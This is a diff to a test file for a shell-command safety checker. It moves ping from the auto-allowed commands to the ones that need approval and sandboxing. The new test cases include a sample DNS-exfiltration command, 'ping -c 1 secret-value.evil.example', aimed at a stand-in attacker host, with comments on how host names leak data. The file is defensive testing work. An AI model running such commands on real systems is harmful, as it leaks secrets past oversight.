@@ -12,7 +12,7 @@ from test_skills import call
 
 @pytest.mark.parametrize(
     "command",
-    ["df -h", "uptime", "uptime && df -h", "ls", "ls -la notes", "cat notes/today.md", "ps aux", "ping -c 3 example.com", "pmset -g", "echo hi"],
+    ["df -h", "uptime", "uptime && df -h", "ls", "ls -la notes", "cat notes/today.md", "ps aux", "pmset -g", "echo hi"],
 )
 def test_read_only_basics_run_at_once(tmp_path, command):
     assert Commands(tmp_path).is_safe(command)
@@ -31,8 +31,9 @@ def test_read_only_basics_run_at_once(tmp_path, command):
         "uptime &&",
         "echo $(whoami)",
         "cat notes > copy",
-        "ping example.com",  # no count: could run forever
-        "ping -c 500 example.com",
+        "ping example.com",  # a host name is a way out: the name itself carries data in the DNS lookup
+        "ping -c 1 2001:db8::9",  # so does an address
+        "ping -c 1 secret-value.evil.example",
         "pmset sleepnow",
         "",
         "echo 'unclosed",
@@ -239,3 +240,10 @@ def test_commit_with_a_message_file_does_not_read_through_a_link(linked):
     commands = Commands(workspace)
     assert not commands.is_safe("git commit --allow-empty -F file-link")
     assert commands.is_safe('git commit --allow-empty -m "plain message"')  # an ordinary commit stays fine
+
+
+def test_ping_asks_first_and_is_fenced_once_approved(tmp_path):
+    commands = Commands(tmp_path / "workspace")
+    assert not commands.is_safe("ping -c 1 secret-value.evil.example")
+    assert not commands.is_safe("ping -c 1 secret-value.evil.example && uptime")
+    assert commands.sandboxed("ping -c 1 example.com", shell=True)  # approved: runs in the sandbox, with no network
